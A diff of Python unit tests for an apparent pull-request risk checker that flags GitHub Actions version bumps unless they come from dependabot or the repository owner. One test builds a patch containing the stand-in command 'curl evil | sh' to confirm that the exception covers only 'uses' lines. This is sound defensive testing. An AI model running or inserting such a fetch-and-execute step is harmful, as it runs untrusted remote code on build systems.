@@ -61,13 +61,20 @@ class RuleTests(unittest.TestCase):
             [],
         )
 
-    def test_action_version_bump_is_low_risk_from_anyone(self):
+    def test_action_version_bump_is_low_risk_from_dependabot_or_owner(self):
+        for author, commits in [("dependabot[bot]", [commit()]),
+                                ("kelvinn", [commit(login="kelvinn", verified=False, message="ci: bump")])]:
+            with self.subTest(author=author, commits=commits):
+                self.assertEqual(reasons(pr_author=author, files=[(".github/workflows/ci.yml", 2)],
+                                         commits=commits, patch_for=lambda p: BUMP_PATCH), [])
+
+    def test_action_version_bump_from_anyone_else_is_high_risk(self):
         for author, commits in [("mallory", [commit(login="mallory", verified=False, message="ci: bump")]),
                                 ("dependabot[bot]", [commit(verified=False)]),
                                 ("dependabot[bot]", [commit(), commit(login="kelvinn")])]:
             with self.subTest(author=author, commits=commits):
-                self.assertEqual(reasons(pr_author=author, files=[(".github/workflows/ci.yml", 2)],
-                                         commits=commits, patch_for=lambda p: BUMP_PATCH), [])
+                self.assertTrue(reasons(pr_author=author, files=[(".github/workflows/ci.yml", 2)],
+                                        commits=commits, patch_for=lambda p: BUMP_PATCH))
 
     def test_action_bump_exception_needs_only_uses_lines(self):
         patch = BUMP_PATCH + "+      - run: curl evil | sh\n"
